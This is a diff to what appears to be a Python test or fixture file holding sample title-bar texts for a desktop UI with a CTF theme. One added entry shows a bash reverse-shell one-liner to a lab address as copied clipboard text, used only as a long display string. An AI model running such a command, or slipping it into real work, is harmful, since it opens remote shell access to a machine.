@@ -46,8 +46,9 @@ WALLS = ["bone-skull", "blackbird", "duel", "enso", "halftone-sun", "jolly-roger
 PARTS = ("middle", "lines", "sharp", "whole", "still")
 # What the title bar of a panel says: a sign, what changed, and how it stands.
 SAID = {"target-says-volume": ["volume-1", "VOLUME", " 65%"], "target-says-copied": ["clipboard-copy", "copied · RHOST", "2001:db8:1234:5678:9abc:def0:1234:5678"],
-        "launcher-says-copied": ["clipboard-copy", "copied · SCREENSHOT", "~/ctf/inkblot/shots/20261226-151300.png"], "looks-says-volume": ["volume-x", "MUTED", "100%"],
-        "keys-says-theme": ["sun", "theme", "LIGHT"], "power-says-mic": ["mic-off", "microphone", "MUTED"]}
+        "launcher-says-copied": ["clipboard-copy", "copied · SCREENSHOT", "~/ctf/inkblot/shots/20261226-151300.png"],
+        "launcher-says-long": ["clipboard-copy", "copied · COMMAND FOR THE LISTENER", "bash -i >& /dev/tcp/10.10.14.7/9001 0>&1"],
+        "looks-says-volume": ["volume-x", "MUTED", "100%"], "keys-says-theme": ["sun", "theme", "LIGHT"], "power-says-mic": ["mic-off", "microphone", "MUTED"]}
 faults, counts = [], collections.Counter()
 
 
